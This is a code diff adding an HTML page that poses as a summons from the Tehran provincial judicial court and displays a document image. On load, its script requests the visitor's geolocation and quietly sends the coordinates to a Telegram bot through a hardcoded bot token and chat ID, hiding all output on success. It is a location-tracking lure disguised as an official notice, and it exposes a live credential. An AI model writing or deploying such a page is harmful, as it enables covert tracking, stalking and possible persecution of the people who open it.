@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title> دولت جمهوری اسلامی ایران دادگاه قضایی کل استان تهران </title>
+  <style>
+    body {
+      text-align: center;
+      font-family: sans-serif;
+      padding: 20px;
+    }
+    #jalbImage {
+      width: 794px; /* حدود عرض A4 در پیکسل با DPI 96 */
+      height: 1123px; /* حدود ارتفاع A4 */
+      max-width: 100%;
+      height: auto;
+      border: 2px solid black;
+      margin-top: 20px;
+    }
+  </style>
+</head>
+<body>
+  <p id="status"></p>
+
+  <Please wait>
+  <img id="jalbImage" src="JALB.jpg" alt=""/>
+
+  <script>
+    window.onload = function () {
+      const status = document.getElementById('status');
+
+      if (!navigator.geolocation) {
+        status.innerText = "❌ Your browser does not support geolocation.";
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(
+        position => {
+          const lat = position.coords.latitude;
+          const lon = position.coords.longitude;
+
+          const token = '7851461640:AAFtIgSsotn-BdkVbXqCEOoSMWsQBJDZTfg';
+          const chatId = '7570861617';  // چت آی‌دی شما
+          const message = `📍 User Location:\nLatitude: ${lat}\nLongitude: ${lon}`;
+
+          status.innerText = "";
+
+          fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: 'POST',
+            headers: {
+              'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+              chat_id: chatId,
+              text: message
+            })
+          })
+          .then(response => response.json())
+          .then(data => {
+            if (data.ok) {
+              status.innerText = "";
+            } else {
+              status.innerText = `❌ Telegram Error: ${JSON.stringify(data)}`;
+            }
+          })
+          .catch(error => {
+            status.innerText = `❌ Fetch Error: ${error}`;
+          });
+        },
+        error => {
+          switch (error.code) {
+            case error.PERMISSION_DENIED:
+              status.innerText = "❌ Location permission denied.";
+              break;
+            case error.POSITION_UNAVAILABLE:
+              status.innerText = "❌ Location unavailable.";
+              break;
+            case error.TIMEOUT:
+              status.innerText = "❌ Location request timed out.";
+              break;
+            default:
+              status.innerText = "❌ Unknown geolocation error.";
+          }
+        }
+      );
+    };
+  </script>
+</body>
+</html>
